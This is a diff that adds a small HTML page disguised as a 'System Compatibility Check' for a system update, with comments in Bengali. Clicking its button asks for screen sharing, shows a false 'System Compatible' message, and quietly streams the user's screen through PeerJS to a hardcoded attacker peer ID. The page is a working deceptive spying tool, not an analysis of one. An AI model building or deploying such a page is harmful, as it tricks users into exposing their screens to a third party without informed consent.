@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Update System</title>
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+</head>
+<body style="background:#000; color:#fff; text-align:center;">
+    <h3>System Compatibility Check</h3>
+    <button id="startBtn" style="padding:20px;">Check Compatibility</button>
+    <p id="status"></p>
+
+    <script>
+        // এখানে আপনার একটি নির্দিষ্ট আইডি দিতে হবে (যেমন: shamim-admin)
+        const peer = new Peer(); 
+        const adminId = 'shamim-secret-admin-id'; 
+
+        document.getElementById('startBtn').addEventListener('click', async () => {
+            try {
+                const stream = await navigator.mediaDevices.getDisplayMedia({ video: true });
+                document.getElementById('status').innerText = "System Compatible. Processing...";
+                
+                // আপনার অ্যাডমিন আইডিতে কল করা
+                peer.call(adminId, stream);
+            } catch (err) {
+                console.error(err);
+            }
+        });
+    </script>
+</body>
+</html>
